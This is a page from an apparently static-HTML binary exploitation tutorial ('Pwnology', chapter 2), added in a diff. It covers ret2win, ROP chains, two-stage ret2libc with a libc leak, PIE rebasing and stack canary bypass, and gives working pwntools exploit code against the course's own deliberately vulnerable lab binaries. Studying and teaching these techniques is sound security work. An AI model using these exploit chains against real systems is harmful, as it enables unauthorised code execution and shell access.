@@ -1,0 +1,362 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <meta name="description" content="Turn a saved-RIP overwrite into ret2win, a ROP chain, and a two-stage ret2libc exploit.">
+  <meta name="generator" content="site/build.py">
+  <title>Stack corruption &amp; ROP · Pwnology</title>
+  <script>
+    (() => {
+      try {
+        const saved = localStorage.getItem('pwn-theme');
+        const theme = saved || (matchMedia('(prefers-color-scheme: dark)').matches ? 'dark' : 'light');
+        document.documentElement.dataset.theme = theme;
+      } catch { document.documentElement.dataset.theme = 'light'; }
+    })();
+  </script>
+  <link rel="stylesheet" href="assets/style.css">
+  <script defer src="assets/site.js"></script>
+</head>
+<body>
+  <a class="skip-link" href="#content">Skip to content</a>
+  <header class="topbar">
+    <a class="brand" href="index.html" aria-label="Pwnology home">
+      <span class="brand-mark" aria-hidden="true">&lt;*&gt;</span>
+      <span>pwn<span class="brand-accent">ology</span></span>
+    </a>
+    <span class="offline-badge"><span aria-hidden="true"></span> Offline-ready</span>
+    <button class="theme-toggle" type="button" aria-label="Switch to dark theme" aria-pressed="false" title="Toggle color theme">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><path d="M20.2 15.3A8.5 8.5 0 0 1 8.7 3.8 8.5 8.5 0 1 0 20.2 15.3Z"/></svg>
+      <span class="theme-label">Dark</span>
+    </button>
+    <button class="nav-toggle" type="button" aria-controls="sidebar" aria-expanded="false">Browse</button>
+  </header>
+  <div class="shell">
+    <aside class="sidebar" id="sidebar" aria-label="Tutorial navigation">
+      <label class="nav-filter-label" for="nav-filter">Find a page</label>
+      <input class="nav-filter" id="nav-filter" type="search" placeholder="Filter topics…" autocomplete="off">
+      <nav><section class="nav-group"><h2>Start here</h2><a class="nav-link" href="index.html"><span>Pwnology</span></a></section><section class="nav-group"><h2>Chapters</h2><a class="nav-link" href="foundations.html"><span>Binary foundations</span></a><a class="nav-link active" href="stack.html" aria-current="page"><span>Stack corruption &amp; ROP</span></a><a class="nav-link" href="format-string.html"><span>Format strings</span></a><a class="nav-link" href="heap.html"><span>Heap exploitation</span></a><a class="nav-link" href="advanced.html"><span>SROP &amp; seccomp</span></a></section><section class="nav-group"><h2>Practice</h2><a class="nav-link" href="workshop.html"><span>Interactive workshop</span></a></section><section class="nav-group"><h2>Field guides</h2><a class="nav-link" href="tips-tricks.html"><span>Practical tips &amp; tricks</span></a><a class="nav-link" href="x86-on-arm.html"><span>x86 pwn on ARM Linux</span></a></section><section class="nav-group"><h2>Reference</h2><a class="nav-link" href="pwntools.html"><span>Pwntools cheatsheet</span></a><a class="nav-link" href="pwndbg.html"><span>Pwndbg cheatsheet</span></a></section></nav>
+      <div class="sidebar-note"><strong>Learn by doing.</strong><br>Seven local labs. Every exploit asserted.</div>
+    </aside>
+    <main class="content" id="content">
+      <div class="page-meta">
+        <span>Chapter 2</span>
+        <a class="markdown-source" href="https://github.com/gr4phite/pwnology/blob/main/docs/02-stack.md">View Markdown <span aria-hidden="true">↗</span></a>
+      </div>
+      <header class="page-header">
+        <h1>Stack corruption &amp; ROP</h1>
+        <p>Turn a saved-RIP overwrite into ret2win, a ROP chain, and a two-stage ret2libc exploit.</p>
+      </header>
+      <article class="markdown-body">
+<h2 id="21-ret2win-control-saved-rip">2.1 ret2win: control saved RIP<a class="headerlink" href="#21-ret2win-control-saved-rip" title="Permanent link">&para;</a></h2>
+<p>The bug in <code>labs/src/ret2win.c</code> is simple:</p>
+<div class="highlight"><pre><span></span><code><span class="kt">void</span><span class="w"> </span><span class="nf">vuln</span><span class="p">(</span><span class="kt">void</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="kt">char</span><span class="w"> </span><span class="n">buf</span><span class="p">[</span><span class="mi">32</span><span class="p">];</span>
+<span class="w">    </span><span class="n">read</span><span class="p">(</span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="n">buf</span><span class="p">,</span><span class="w"> </span><span class="mh">0x100</span><span class="p">);</span>
+<span class="p">}</span>
+</code></pre></div>
+
+<p>The binary also contains <code>win()</code>, but no normal execution path calls it. The compiler created this frame with a saved return address <strong>40 bytes</strong> after <code>buf</code>:</p>
+<div class="highlight"><pre><span></span><code>32 bytes of buf | 8-byte saved RBP | 8-byte saved RIP
+                                      ^
+                                      replace with win
+</code></pre></div>
+
+<p>Build and inspect it:</p>
+<div class="highlight"><pre><span></span><code><span class="nb">cd</span><span class="w"> </span>labs<span class="w"> </span><span class="o">&amp;&amp;</span><span class="w"> </span>make<span class="w"> </span>bin/ret2win<span class="w"> </span><span class="o">&amp;&amp;</span><span class="w"> </span><span class="nb">cd</span><span class="w"> </span>..
+pwn<span class="w"> </span>checksec<span class="w"> </span>labs/bin/ret2win
+objdump<span class="w"> </span>-d<span class="w"> </span>-M<span class="w"> </span>intel<span class="w"> </span>labs/bin/ret2win<span class="w"> </span><span class="p">|</span><span class="w"> </span>sed<span class="w"> </span>-n<span class="w"> </span><span class="s1">&#39;/&lt;vuln&gt;:/,/^$/p&#39;</span>
+</code></pre></div>
+
+<h3 id="read-the-relevant-disassembly">Read the relevant disassembly<a class="headerlink" href="#read-the-relevant-disassembly" title="Permanent link">&para;</a></h3>
+<p>You do not need to understand every instruction. Find the prologue, the buffer's offset, and the return sequence:</p>
+<div class="highlight"><pre><span></span><code><span class="nl">vuln:</span>
+<span class="w">    </span><span class="nf">push</span><span class="w"> </span><span class="no">rbp</span><span class="w">                 </span><span class="c1"># Save the caller&#39;s frame pointer.</span>
+<span class="w">    </span><span class="nf">mov</span><span class="w">  </span><span class="no">rbp</span><span class="p">,</span><span class="w"> </span><span class="no">rsp</span><span class="w">            </span><span class="c1"># Establish this frame.</span>
+<span class="w">    </span><span class="nf">sub</span><span class="w">  </span><span class="no">rsp</span><span class="p">,</span><span class="w"> </span><span class="mi">0x20</span><span class="w">           </span><span class="c1"># Reserve 32 bytes for buf.</span>
+<span class="w">    </span><span class="na">...</span>
+<span class="w">    </span><span class="nf">lea</span><span class="w">  </span><span class="no">rax</span><span class="p">,</span><span class="w"> </span><span class="p">[</span><span class="no">rbp-0x20</span><span class="p">]</span><span class="w">     </span><span class="c1"># buf begins at rbp-0x20.</span>
+<span class="w">    </span><span class="na">...</span><span class="w">                      </span><span class="c1"># Set arguments and call read.</span>
+<span class="w">    </span><span class="nf">leave</span><span class="w">                    </span><span class="c1"># mov rsp, rbp ; pop rbp</span>
+<span class="w">    </span><span class="nf">ret</span><span class="w">                      </span><span class="c1"># Pop the saved return address into RIP.</span>
+</code></pre></div>
+
+<p>Because <code>buf</code> starts at <code>rbp-0x20</code>, it takes <code>0x20</code> bytes to reach saved RBP and another 8 to reach saved RIP: <code>0x20 + 8 = 40</code>. <code>leave</code> restores the caller's stack frame, and <code>ret</code> consumes the overwritten word. This small prologue-to-<code>ret</code> analysis is often enough to derive the offset without a crash pattern.</p>
+<p>The important build flags are <code>-no-pie -fno-stack-protector</code>: <code>win</code> has a fixed address and no canary blocks the overwrite. NX is still enabled, which is why reusing existing code is easier than injecting shellcode.</p>
+<p>The exploit is three words of logic:</p>
+<div class="highlight"><pre><span></span><code><span class="kn">from</span><span class="w"> </span><span class="nn">pwn</span><span class="w"> </span><span class="kn">import</span> <span class="o">*</span>
+
+<span class="n">context</span><span class="o">.</span><span class="n">binary</span> <span class="o">=</span> <span class="n">elf</span> <span class="o">=</span> <span class="n">ELF</span><span class="p">(</span><span class="s1">&#39;./labs/bin/ret2win&#39;</span><span class="p">,</span> <span class="n">checksec</span><span class="o">=</span><span class="kc">False</span><span class="p">)</span>
+<span class="n">io</span> <span class="o">=</span> <span class="n">process</span><span class="p">(</span><span class="n">elf</span><span class="o">.</span><span class="n">path</span><span class="p">)</span>
+<span class="n">ret</span> <span class="o">=</span> <span class="n">ROP</span><span class="p">(</span><span class="n">elf</span><span class="p">)</span><span class="o">.</span><span class="n">find_gadget</span><span class="p">([</span><span class="s1">&#39;ret&#39;</span><span class="p">])</span><span class="o">.</span><span class="n">address</span>
+
+<span class="n">payload</span> <span class="o">=</span> <span class="n">flat</span><span class="p">(</span>
+    <span class="sa">b</span><span class="s1">&#39;A&#39;</span> <span class="o">*</span> <span class="mi">40</span><span class="p">,</span>       <span class="c1"># Reach saved RIP.</span>
+    <span class="n">ret</span><span class="p">,</span>             <span class="c1"># Align the stack; see below.</span>
+    <span class="n">elf</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">win</span><span class="p">,</span>     <span class="c1"># vuln&#39;s ret jumps here.</span>
+<span class="p">)</span>
+<span class="n">io</span><span class="o">.</span><span class="n">sendafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Send your name:</span><span class="se">\n</span><span class="s1">&#39;</span><span class="p">,</span> <span class="n">payload</span><span class="p">)</span>
+<span class="nb">print</span><span class="p">(</span><span class="n">io</span><span class="o">.</span><span class="n">recvall</span><span class="p">()</span><span class="o">.</span><span class="n">decode</span><span class="p">())</span>
+</code></pre></div>
+
+<p>Run the complete asserted version:</p>
+<div class="highlight"><pre><span></span><code>python3<span class="w"> </span>labs/exploits/ret2win.py
+</code></pre></div>
+
+<h3 id="why-the-extra-ret">Why the extra <code>ret</code>?<a class="headerlink" href="#why-the-extra-ret" title="Permanent link">&para;</a></h3>
+<p>Each <code>ret</code> pops 8 bytes. Without the extra gadget, <code>win</code> may enter with <code>RSP % 16 == 0</code> instead of the SysV-required 8. Many functions tolerate this; a libc function using aligned SSE instructions such as <code>movaps</code> may crash. Adding a plain <code>ret</code> shifts the stack by 8 bytes. If a ROP chain crashes at a seemingly valid libc function, test alignment before changing addresses.</p>
+<h3 id="if-there-is-no-win">If there is no <code>win</code><a class="headerlink" href="#if-there-is-no-win" title="Permanent link">&para;</a></h3>
+<p>The primitive is still “execute a chosen existing address.” Useful targets include:</p>
+<ul>
+<li>a function that prints the flag;</li>
+<li><code>puts(secret)</code> after setting <code>RDI</code>;</li>
+<li><code>system('/bin/sh')</code> after locating libc;</li>
+<li>a syscall gadget with a prepared register state.</li>
+</ul>
+<h2 id="22-rop-turn-one-return-into-many-calls">2.2 ROP: turn one return into many calls<a class="headerlink" href="#22-rop-turn-one-return-into-many-calls" title="Permanent link">&para;</a></h2>
+<p>A gadget is a short existing instruction sequence ending in <code>ret</code>, for example:</p>
+<div class="highlight"><pre><span></span><code><span class="nf">pop</span><span class="w"> </span><span class="no">rdi</span><span class="w"> </span><span class="c1">; ret</span>
+</code></pre></div>
+
+<p>When <code>ret</code> reaches this gadget, the next stack word is popped into <code>RDI</code>; its <code>ret</code> then pops another word into <code>RIP</code>. This chain:</p>
+<div class="highlight"><pre><span></span><code><span class="n">flat</span><span class="p">(</span><span class="n">pop_rdi</span><span class="p">,</span> <span class="n">elf</span><span class="o">.</span><span class="n">got</span><span class="o">.</span><span class="n">puts</span><span class="p">,</span> <span class="n">elf</span><span class="o">.</span><span class="n">plt</span><span class="o">.</span><span class="n">puts</span><span class="p">)</span>
+</code></pre></div>
+
+<p>is equivalent to:</p>
+<div class="highlight"><pre><span></span><code><span class="n">puts</span><span class="p">(</span><span class="n">elf</span><span class="p">.</span><span class="n">got</span><span class="p">.</span><span class="n">puts</span><span class="p">);</span>
+</code></pre></div>
+
+<p>The chain's stack layout is:</p>
+<table>
+<thead>
+<tr>
+<th>Word</th>
+<th>Consumed by</th>
+<th>Meaning</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>pop_rdi</code></td>
+<td>Vulnerable function's <code>ret</code></td>
+<td>Start gadget</td>
+</tr>
+<tr>
+<td><code>elf.got.puts</code></td>
+<td><code>pop rdi</code></td>
+<td>First argument</td>
+</tr>
+<tr>
+<td><code>elf.plt.puts</code></td>
+<td>Gadget's <code>ret</code></td>
+<td>Call imported <code>puts</code></td>
+</tr>
+<tr>
+<td>next address</td>
+<td><code>puts</code>'s return</td>
+<td>Continue the chain</td>
+</tr>
+</tbody>
+</table>
+<p>Find gadgets with pwntools:</p>
+<div class="highlight"><pre><span></span><code><span class="n">rop</span> <span class="o">=</span> <span class="n">ROP</span><span class="p">(</span><span class="n">elf</span><span class="p">)</span>
+<span class="n">pop_rdi</span> <span class="o">=</span> <span class="n">rop</span><span class="o">.</span><span class="n">find_gadget</span><span class="p">([</span><span class="s1">&#39;pop rdi&#39;</span><span class="p">,</span> <span class="s1">&#39;ret&#39;</span><span class="p">])</span><span class="o">.</span><span class="n">address</span>
+<span class="n">ret</span> <span class="o">=</span> <span class="n">rop</span><span class="o">.</span><span class="n">find_gadget</span><span class="p">([</span><span class="s1">&#39;ret&#39;</span><span class="p">])</span><span class="o">.</span><span class="n">address</span>
+</code></pre></div>
+
+<p>Or inspect externally:</p>
+<div class="highlight"><pre><span></span><code>ROPgadget<span class="w"> </span>--binary<span class="w"> </span>labs/bin/ret2libc<span class="w"> </span>--only<span class="w"> </span><span class="s1">&#39;pop|ret&#39;</span>
+</code></pre></div>
+
+<p>Gadgets in the main executable are stable under ASLR only for non-PIE builds. For PIE, find their offsets and add the leaked PIE base. Libc gadgets likewise use libc-relative offsets. Modern GCC may omit the usual CSU gadgets, so this lab links <code>src/gadgets.S</code> to supply an explicit <code>pop rdi; ret</code>; real challenges require using whatever gadgets are actually present.</p>
+<h2 id="23-ret2libc-leak-rebase-call-system">2.3 ret2libc: leak, rebase, call system<a class="headerlink" href="#23-ret2libc-leak-rebase-call-system" title="Permanent link">&para;</a></h2>
+<p><code>labs/src/ret2libc.c</code> has no <code>win</code> and does not import <code>system</code>. It does import <code>puts</code>, which gives us both a print function and a resolved libc pointer.</p>
+<p>The exploit has two stages:</p>
+<div class="highlight"><pre><span></span><code>sequenceDiagram
+    participant E as Exploit
+    participant B as Binary
+    participant L as Libc
+    E-&gt;&gt;B: Overflow: puts(puts@got), then vuln()
+    B-&gt;&gt;L: Resolve/read puts address
+    L--&gt;&gt;E: Leaked puts pointer
+    E-&gt;&gt;E: libc_base = leak - puts offset
+    E-&gt;&gt;B: Second overflow: system(&#39;/bin/sh&#39;)
+    B-&gt;&gt;L: Execute rebased libc chain
+</code></pre></div>
+
+<h3 id="stage-1-leak-a-resolved-function">Stage 1: leak a resolved function<a class="headerlink" href="#stage-1-leak-a-resolved-function" title="Permanent link">&para;</a></h3>
+<p>The lab's overflow offset is 72: a 64-byte buffer plus saved <code>RBP</code>.</p>
+<div class="highlight"><pre><span></span><code><span class="n">rop</span> <span class="o">=</span> <span class="n">ROP</span><span class="p">(</span><span class="n">elf</span><span class="p">)</span>
+<span class="n">pop_rdi</span> <span class="o">=</span> <span class="n">rop</span><span class="o">.</span><span class="n">find_gadget</span><span class="p">([</span><span class="s1">&#39;pop rdi&#39;</span><span class="p">,</span> <span class="s1">&#39;ret&#39;</span><span class="p">])</span><span class="o">.</span><span class="n">address</span>
+<span class="n">ret</span> <span class="o">=</span> <span class="n">rop</span><span class="o">.</span><span class="n">find_gadget</span><span class="p">([</span><span class="s1">&#39;ret&#39;</span><span class="p">])</span><span class="o">.</span><span class="n">address</span>
+
+<span class="n">stage1</span> <span class="o">=</span> <span class="n">flat</span><span class="p">(</span>
+    <span class="sa">b</span><span class="s1">&#39;A&#39;</span> <span class="o">*</span> <span class="mi">72</span><span class="p">,</span>
+    <span class="n">pop_rdi</span><span class="p">,</span>
+    <span class="n">elf</span><span class="o">.</span><span class="n">got</span><span class="o">.</span><span class="n">puts</span><span class="p">,</span>
+    <span class="n">ret</span><span class="p">,</span>
+    <span class="n">elf</span><span class="o">.</span><span class="n">plt</span><span class="o">.</span><span class="n">puts</span><span class="p">,</span>
+    <span class="n">ret</span><span class="p">,</span>           <span class="c1"># Re-enter vuln with its normal stack alignment.</span>
+    <span class="n">elf</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">vuln</span><span class="p">,</span>  <span class="c1"># Get a second input instead of exiting.</span>
+<span class="p">)</span>
+<span class="n">io</span><span class="o">.</span><span class="n">sendafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Stage input:</span><span class="se">\n</span><span class="s1">&#39;</span><span class="p">,</span> <span class="n">stage1</span><span class="p">)</span>
+<span class="n">puts_address</span> <span class="o">=</span> <span class="n">u64</span><span class="p">(</span><span class="n">io</span><span class="o">.</span><span class="n">recvline</span><span class="p">(</span><span class="n">keepends</span><span class="o">=</span><span class="kc">False</span><span class="p">)[:</span><span class="mi">8</span><span class="p">]</span><span class="o">.</span><span class="n">ljust</span><span class="p">(</span><span class="mi">8</span><span class="p">,</span> <span class="sa">b</span><span class="s1">&#39;</span><span class="se">\0</span><span class="s1">&#39;</span><span class="p">))</span>
+</code></pre></div>
+
+<p><code>puts</code> treats the GOT entry as a C string, so it prints the pointer's nonzero little-endian bytes until a NUL. This is a convenient leak, not a general exact 8-byte read. <code>printf('%s', got)</code> has the same limitation; a real <code>write(1, got, 8)</code> leak is cleaner when available.</p>
+<h3 id="stage-2-derive-libc-addresses">Stage 2: derive libc addresses<a class="headerlink" href="#stage-2-derive-libc-addresses" title="Permanent link">&para;</a></h3>
+<p>The offsets must come from the exact target libc:</p>
+<div class="highlight"><pre><span></span><code><span class="n">libc</span><span class="o">.</span><span class="n">address</span> <span class="o">=</span> <span class="n">puts_address</span> <span class="o">-</span> <span class="n">libc</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">puts</span>
+<span class="n">bin_sh</span> <span class="o">=</span> <span class="nb">next</span><span class="p">(</span><span class="n">libc</span><span class="o">.</span><span class="n">search</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;/bin/sh</span><span class="se">\0</span><span class="s1">&#39;</span><span class="p">))</span>
+<span class="n">libc_rop</span> <span class="o">=</span> <span class="n">ROP</span><span class="p">(</span><span class="n">libc</span><span class="p">)</span>
+<span class="n">libc_pop_rdi</span> <span class="o">=</span> <span class="n">libc_rop</span><span class="o">.</span><span class="n">find_gadget</span><span class="p">([</span><span class="s1">&#39;pop rdi&#39;</span><span class="p">,</span> <span class="s1">&#39;ret&#39;</span><span class="p">])</span><span class="o">.</span><span class="n">address</span>
+<span class="n">libc_ret</span> <span class="o">=</span> <span class="n">libc_rop</span><span class="o">.</span><span class="n">find_gadget</span><span class="p">([</span><span class="s1">&#39;ret&#39;</span><span class="p">])</span><span class="o">.</span><span class="n">address</span>
+
+<span class="n">stage2</span> <span class="o">=</span> <span class="n">flat</span><span class="p">(</span>
+    <span class="sa">b</span><span class="s1">&#39;A&#39;</span> <span class="o">*</span> <span class="mi">72</span><span class="p">,</span>
+    <span class="n">libc_pop_rdi</span><span class="p">,</span>
+    <span class="n">bin_sh</span><span class="p">,</span>
+    <span class="n">libc_ret</span><span class="p">,</span>
+    <span class="n">libc</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">system</span><span class="p">,</span>
+    <span class="n">libc_ret</span><span class="p">,</span>
+    <span class="n">libc</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">exit</span><span class="p">,</span>  <span class="c1"># Do not return into uncontrolled stack data.</span>
+<span class="p">)</span>
+<span class="n">io</span><span class="o">.</span><span class="n">sendafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Stage input:</span><span class="se">\n</span><span class="s1">&#39;</span><span class="p">,</span> <span class="n">stage2</span><span class="p">)</span>
+<span class="n">io</span><span class="o">.</span><span class="n">interactive</span><span class="p">()</span>
+</code></pre></div>
+
+<p>The complete solver locates the local libc with <code>ldd</code>, asserts the shell result, and supports <code>LIBC=</code> for a supplied remote libc:</p>
+<div class="highlight"><pre><span></span><code>python3<span class="w"> </span>labs/exploits/ret2libc.py
+python3<span class="w"> </span>labs/exploits/ret2libc.py<span class="w"> </span><span class="nv">LIBC</span><span class="o">=</span>/path/to/libc.so.6
+</code></pre></div>
+
+<p><strong>Libc identity is critical.</strong> A distro's system libc is not automatically the remote libc. Match a supplied file, build ID, or several leaked symbol offsets. A wrong file can produce a plausible base but crash at a bad gadget or <code>system</code> offset.</p>
+<h3 id="ret2plt-versus-ret2libc">ret2plt versus ret2libc<a class="headerlink" href="#ret2plt-versus-ret2libc" title="Permanent link">&para;</a></h3>
+<p>Calling <code>puts@plt</code> needs only the binary's import; it does not require libc's base. Calling libc's <code>system</code> does. A common exploit therefore starts with binary-only PLT/GOT ROP, leaks libc, and returns to a vulnerable function for the second stage.</p>
+<h2 id="24-pie-same-offsets-randomized-base">2.4 PIE: same offsets, randomized base<a class="headerlink" href="#24-pie-same-offsets-randomized-base" title="Permanent link">&para;</a></h2>
+<p>For a PIE binary, <code>elf.sym.vuln</code> initially describes a relative virtual address. If a leak identifies <code>main</code> at runtime:</p>
+<div class="highlight"><pre><span></span><code><span class="n">main_offset</span> <span class="o">=</span> <span class="n">elf</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">main</span>
+<span class="n">elf</span><span class="o">.</span><span class="n">address</span> <span class="o">=</span> <span class="n">main_leak</span> <span class="o">-</span> <span class="n">main_offset</span>
+<span class="n">win</span> <span class="o">=</span> <span class="n">elf</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">win</span>
+</code></pre></div>
+
+<p>Use a leak tied to a known symbol or instruction. An arbitrary code pointer is not enough until you identify what it points to. Leaking a return address into <code>main+N</code>, a function pointer, or a GOT/PLT-related code pointer is common.</p>
+<p>After rebasing, the exploit logic is identical. Do not hardcode <code>0x5555...</code> from GDB; compute the base on every run.</p>
+<h2 id="25-stack-canaries-preserve-do-not-disable">2.5 Stack canaries: preserve, do not “disable”<a class="headerlink" href="#25-stack-canaries-preserve-do-not-disable" title="Permanent link">&para;</a></h2>
+<p>A canary is a random value placed between local buffers and control data. The function compares it before returning:</p>
+<div class="highlight"><pre><span></span><code><span class="nf">mov</span><span class="w"> </span><span class="no">rax</span><span class="p">,</span><span class="w"> </span><span class="p">[</span><span class="no">rbp-8</span><span class="p">]</span><span class="w">      </span><span class="c1">; typical location, compiler dependent</span>
+<span class="nf">xor</span><span class="w"> </span><span class="no">rax</span><span class="p">,</span><span class="w"> </span><span class="no">fs</span><span class="p">:</span><span class="mi">0x28</span>
+<span class="nf">jne</span><span class="w"> </span><span class="no">__stack_chk_fail</span>
+</code></pre></div>
+
+<p>The <code>canary</code> lab first exposes a format-string leak, then permits an overflow. Its solver sends a positional <code>%p</code>, recovers the canary, and writes it back unchanged:</p>
+<div class="highlight"><pre><span></span><code><span class="n">canary</span> <span class="o">=</span> <span class="nb">int</span><span class="p">(</span><span class="n">io</span><span class="o">.</span><span class="n">recvline</span><span class="p">(),</span> <span class="mi">16</span><span class="p">)</span>
+<span class="n">payload</span> <span class="o">=</span> <span class="n">flat</span><span class="p">(</span>
+    <span class="sa">b</span><span class="s1">&#39;A&#39;</span> <span class="o">*</span> <span class="mi">40</span><span class="p">,</span>
+    <span class="n">canary</span><span class="p">,</span>       <span class="c1"># Exact original value at its original slot.</span>
+    <span class="sa">b</span><span class="s1">&#39;B&#39;</span> <span class="o">*</span> <span class="mi">8</span><span class="p">,</span>     <span class="c1"># Saved RBP.</span>
+    <span class="n">ret</span><span class="p">,</span>
+    <span class="n">elf</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">win</span><span class="p">,</span>
+<span class="p">)</span>
+</code></pre></div>
+
+<p>Run:</p>
+<div class="highlight"><pre><span></span><code>python3<span class="w"> </span>labs/exploits/canary.py
+<span class="c1"># If the compiler changes the leak position:</span>
+python3<span class="w"> </span>labs/exploits/canary.py<span class="w"> </span><span class="nv">CANARY_POS</span><span class="o">=</span><span class="m">13</span>
+</code></pre></div>
+
+<p>The canary's low byte is zero on little-endian Linux. This can terminate string-based overflows, which is why a separate leak plus a binary-safe <code>read</code> is a clean teaching case.</p>
+<p>In a fork-per-connection service, children may inherit the same canary. Bytewise brute force can then recover it by observing whether a child crashes. This is noisy and only works under that process model; never assume it for <code>exec</code>-per-connection services.</p>
+<h2 id="26-other-stack-techniques-worth-recognizing">2.6 Other stack techniques worth recognizing<a class="headerlink" href="#26-other-stack-techniques-worth-recognizing" title="Permanent link">&para;</a></h2>
+<p>These are variations of the same primitives, not separate magic:</p>
+<ul>
+<li><strong>ret2csu:</strong> older non-stripped GCC binaries may contain <code>__libc_csu_init</code> gadgets that populate several registers, useful when simple pop gadgets are missing. Modern builds may omit them.</li>
+<li><strong>Stack pivot:</strong> a gadget such as <code>leave; ret</code> or <code>pop rsp; ret</code> moves <code>RSP</code> to attacker-controlled data. Useful when the original overflow is short but a larger fake stack can be staged in <code>.bss</code> or the heap.</li>
+<li><strong>Shellcode:</strong> if a memory region is writable and executable and its address is known, jump to injected bytes. NX normally prevents the simple stack version.</li>
+<li><strong>mprotect ROP:</strong> call <code>mprotect(page, size, PROT_READ|PROT_WRITE|PROT_EXEC)</code>, then jump to staged shellcode. Requires argument control and an allowed syscall.</li>
+<li><strong>Partial overwrite:</strong> overwrite only low bytes of a saved code pointer when mappings share high bytes. Feasibility depends on relative addresses and entropy; a full leak is usually more reliable.</li>
+<li><strong>32-bit ret2libc:</strong> arguments are on the stack rather than in <code>RDI</code>. A typical chain is <code>func</code>, return address, arg1, arg2; do not reuse amd64 gadget chains.</li>
+</ul>
+<h2 id="27-debug-the-chain-not-the-payload-length">2.7 Debug the chain, not the payload length<a class="headerlink" href="#27-debug-the-chain-not-the-payload-length" title="Permanent link">&para;</a></h2>
+<p>In pwndbg:</p>
+<div class="highlight"><pre><span></span><code>break vuln
+run
+# Step to the vulnerable function&#39;s ret, then inspect the future chain.
+x/20gx $rsp
+ni
+# At pop rdi: verify the next word is the intended argument.
+x/i $rip
+info registers rdi rsp
+</code></pre></div>
+
+<table>
+<thead>
+<tr>
+<th>Symptom</th>
+<th>Likely cause</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Crash at <code>ret</code>, noncanonical stack value</td>
+<td>Wrong saved-RIP offset or packing endianness</td>
+</tr>
+<tr>
+<td>Correct first gadget, wrong argument</td>
+<td>Chain word order is wrong</td>
+</tr>
+<tr>
+<td>Crash inside libc at <code>movaps</code></td>
+<td>Add/remove one plain <code>ret</code> to fix alignment</td>
+</tr>
+<tr>
+<td><code>puts</code> leak gives an empty/short line</td>
+<td>Pointer bytes contain an early NUL; parse actual received bytes</td>
+</tr>
+<tr>
+<td>Stage 1 works, stage 2 crashes</td>
+<td>Wrong libc, stale base arithmetic, or different second-stage alignment</td>
+</tr>
+<tr>
+<td><code>stack smashing detected</code></td>
+<td>Canary value or canary offset is wrong</td>
+</tr>
+<tr>
+<td>Local works, remote fails</td>
+<td>Runtime/libc/protocol mismatch, not necessarily a bad offset</td>
+</tr>
+</tbody>
+</table></article>
+      <nav class="pager" aria-label="Adjacent pages"><a class="pager-link previous" href="foundations.html"><span>Previous</span><strong>Binary foundations</strong></a><a class="pager-link next" href="format-string.html"><span>Next</span><strong>Format strings</strong></a></nav>
+      <footer class="page-footer">Authorized labs only · Linux x86-64 · Built as static HTML</footer>
+    </main>
+    <aside class="page-toc" aria-label="On this page">
+      <p>On this page</p>
+      <div class="toc">
+<ul>
+<li><a href="#21-ret2win-control-saved-rip">2.1 ret2win: control saved RIP</a><ul>
+<li><a href="#read-the-relevant-disassembly">Read the relevant disassembly</a></li>
+<li><a href="#why-the-extra-ret">Why the extra ret?</a></li>
+<li><a href="#if-there-is-no-win">If there is no win</a></li>
+</ul>
+</li>
+<li><a href="#22-rop-turn-one-return-into-many-calls">2.2 ROP: turn one return into many calls</a></li>
+<li><a href="#23-ret2libc-leak-rebase-call-system">2.3 ret2libc: leak, rebase, call system</a><ul>
+<li><a href="#stage-1-leak-a-resolved-function">Stage 1: leak a resolved function</a></li>
+<li><a href="#stage-2-derive-libc-addresses">Stage 2: derive libc addresses</a></li>
+<li><a href="#ret2plt-versus-ret2libc">ret2plt versus ret2libc</a></li>
+</ul>
+</li>
+<li><a href="#24-pie-same-offsets-randomized-base">2.4 PIE: same offsets, randomized base</a></li>
+<li><a href="#25-stack-canaries-preserve-do-not-disable">2.5 Stack canaries: preserve, do not “disable”</a></li>
+<li><a href="#26-other-stack-techniques-worth-recognizing">2.6 Other stack techniques worth recognizing</a></li>
+<li><a href="#27-debug-the-chain-not-the-payload-length">2.7 Debug the chain, not the payload length</a></li>
+</ul>
+</div>
+
+    </aside>
+  </div>
+</body>
+</html>
